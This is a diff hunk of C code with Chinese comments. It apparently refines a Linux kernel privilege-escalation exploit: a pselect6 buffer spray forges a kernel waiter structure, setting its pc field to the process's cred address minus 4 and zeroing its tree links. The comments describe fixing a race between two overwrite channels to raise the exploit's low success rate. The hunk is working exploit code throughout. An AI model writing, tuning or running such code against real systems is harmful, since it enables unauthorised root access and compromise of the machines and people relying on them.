@@ -3189,6 +3189,20 @@ static void stamp_waiter(void)
           if (getenv("G12_FIX_OPEN")) { int _oi; for (_oi = 0; _oi < 360; _oi++) if (open("/dev/null", O_RDONLY) >= 0) _ok++; }
           mark("ps-fix-open");
         }
+        /* ★A679（round 1291）决定性修正：**最后一条盖章通道是 _hb**（pselect(320,_hb,...)），
+         * 它把 waiter-0x08..waiter+0x70 整块覆盖 ⇒ 之前写到 buf+0x80/0x88/0x90 的
+         * (MCAST 通道) 全部被盖掉。这正是"落地率只有 7~17%"的真正来源：
+         * 不是 perf 随机，而是**两条盖章通道在竞争**（触发早于本行 ⇒ 用 buf 的值；晚于 ⇒ 用 _hb 的值）。
+         * 修法：把 leaf-zero 三字段直接写进 _hb（+0x08=pc / +0x10=rb_right / +0x18=rb_left）。*/
+        if (getenv("G12_LZ2_HB")) {
+            uint64_t _pcv = (uint64_t)strtoull(getenv("G12_LZ2_PC") ? getenv("G12_LZ2_PC") : "0", NULL, 0);
+            if (!_pcv) _pcv = g_my_cred ? ((uint64_t)g_my_cred - 4ULL) : 0xdead0000ULL;
+            *(uint64_t *)(_hb + 0x08) = _pcv;   /* waiter.pc = cred-4（或探针毒值）*/
+            *(uint64_t *)(_hb + 0x10) = 0;      /* waiter.rb_right = 0 */
+            *(uint64_t *)(_hb + 0x18) = 0;      /* waiter.rb_left  = 0 ⇒ +0x168 leaf 分支 */
+            { char _mb[128]; snprintf(_mb, sizeof _mb, "lz2-hb pc=%llx cred=%llx (leaf: *(pc+8)=0)",
+                (unsigned long long)_pcv, (unsigned long long)g_my_cred); mark(_mb); }
+        }
         { struct timeval _tv; _tv.tv_sec = 0; _tv.tv_usec = 0;
           long _rp = syscall(SYS_pselect6, 320, _hb, _hb + _sz3, _hb + 2 * _sz3, &_tv, (void *)0);
           char _hb2[128]; snprintf(_hb2, sizeof _hb2, "ps-fix r=%ld lk=%llx pr=%llx tg=%llx",
